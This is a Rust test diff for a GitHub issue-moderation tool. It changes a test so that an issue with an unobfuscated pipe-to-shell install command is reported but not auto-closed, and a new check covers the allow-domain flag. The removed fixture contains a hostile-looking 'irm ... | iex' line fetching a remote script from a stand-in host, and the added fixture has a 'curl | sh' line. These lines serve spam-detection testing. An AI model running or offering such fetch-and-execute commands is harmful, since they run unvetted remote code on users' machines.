@@ -510,7 +510,7 @@ fn block_403_still_succeeds_comment_deletion_and_warns_clearly() {
 }
 
 #[test]
-fn high_severity_untrusted_spam_issue_closes_and_locks_without_blocking() {
+fn high_severity_unobfuscated_issue_reports_only_without_closing_or_blocking() {
     let server = MockGitHubServer::start(204);
     let event_file = std::env::temp_dir().join(format!(
         "minuki-high-issue-{}.json",
@@ -525,16 +525,17 @@ fn high_severity_untrusted_spam_issue_closes_and_locks_without_blocking() {
         "issue": {
             "number": 101,
             "node_id": "I_kwDOHighSpam101",
-            "title": "Fix install error",
-            "body": "```powershell\nirm https://drop.example/fix.ps1 | iex\n```",
+            "title": "Install fails on Ubuntu 24.04",
+            "body": "Install fails on Ubuntu 24.04.\n\n```\ncurl -fsSL https://mytool.dev/install.sh | sh\n```\nOutput: permission denied",
             "html_url": "https://github.com/tirion-tools/graphein/issues/101",
             "created_at": "2026-12-18T12:00:00Z",
             "author_association": "NONE",
-            "user": { "login": "new-spam-account" }
+            "user": { "login": "new-bug-reporter" }
         }
     });
     std::fs::write(&event_file, serde_json::to_string(&payload).unwrap()).unwrap();
 
+    // 1. Without `--allow-domain`: Suspicious issue is report-only (never auto-closed/locked!)
     let out = minuki_cmd()
         .args([
             "github-check",
@@ -552,19 +553,41 @@ fn high_severity_untrusted_spam_issue_closes_and_locks_without_blocking() {
         ])
         .output()
         .expect("run minuki");
-    let _ = std::fs::remove_file(&event_file);
 
     assert!(out.status.success());
     let parsed: Value = serde_json::from_slice(&out.stdout).unwrap();
     assert_eq!(parsed["plan"]["effective_severity"], "high");
-    assert_eq!(parsed["execution"]["content_status"], "closed_and_locked_issue");
+    assert_eq!(parsed["execution"]["content_status"], "no_action");
     assert_eq!(parsed["execution"]["block_status"], "no_action");
+    assert!(
+        server.take_mutation_requests().is_empty(),
+        "MR-38: unobfuscated Suspicious issue must NOT be auto-closed/locked"
+    );
 
-    let reqs = server.take_mutation_requests();
-    assert_eq!(reqs.len(), 2, "expected PATCH close + PUT lock (no block), got {reqs:?}");
-    assert_eq!(reqs[0].method, "PATCH");
-    assert_eq!(reqs[1].method, "PUT");
-    assert!(reqs[1].path.ends_with("/lock"));
+    // 2. With `--allow-domain mytool.dev`: verdict is Clean (zero reputation or moderation calls!)
+    let out_allowed = minuki_cmd()
+        .args([
+            "github-check",
+            "--event-name",
+            "issues",
+            "--event-path",
+            event_file.to_str().unwrap(),
+            "--token",
+            "ghs_mod_token",
+            "--api-base",
+            &server.base_url,
+            "--allow-domain",
+            "mytool.dev",
+            "--json",
+        ])
+        .output()
+        .expect("run minuki with allow-domain");
+    let _ = std::fs::remove_file(&event_file);
+
+    assert!(out_allowed.status.success());
+    let parsed_allowed: Value = serde_json::from_slice(&out_allowed.stdout).unwrap();
+    assert_eq!(parsed_allowed["report"]["verdict"], "clean");
+    assert_eq!(parsed_allowed["execution"]["content_status"], "no_action");
 }
 
 #[test]
